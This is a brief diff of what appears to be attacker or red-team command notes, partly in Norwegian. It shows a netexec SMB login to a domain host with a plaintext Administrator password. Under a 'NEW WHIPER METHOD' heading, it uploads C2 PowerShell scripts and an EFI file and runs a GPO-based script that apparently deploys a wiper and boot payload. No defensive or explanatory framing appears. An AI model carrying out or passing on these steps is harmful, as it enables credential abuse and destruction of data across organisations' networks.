@@ -174,8 +174,8 @@ netexec smb 192.168.70.10 -u Administrator -p 'Superhemmelig123!' -d corp.nvidia
 
 
 NEW WHIPER METHOD:
-C2-app/PS1-er/shutdownGPO.ps1 
-C2-app/PS1-er/EFI/ItsOverBuddy.ps1 
-C2-app/PS1-er/EFI/boot_hello_text.efi
+upload C2-app/PS1-er/shutdownGPO.ps1 
+upload C2-app/PS1-er/EFI/ItsOverBuddy.ps1 
+upload C2-app/PS1-er/EFI/boot_hello_text.efi
 
 CMD -> shutdownGPO.ps1 -SourceScript ItsOverBuddy.ps1 -SourceExtraFile boot_hello_text.efi
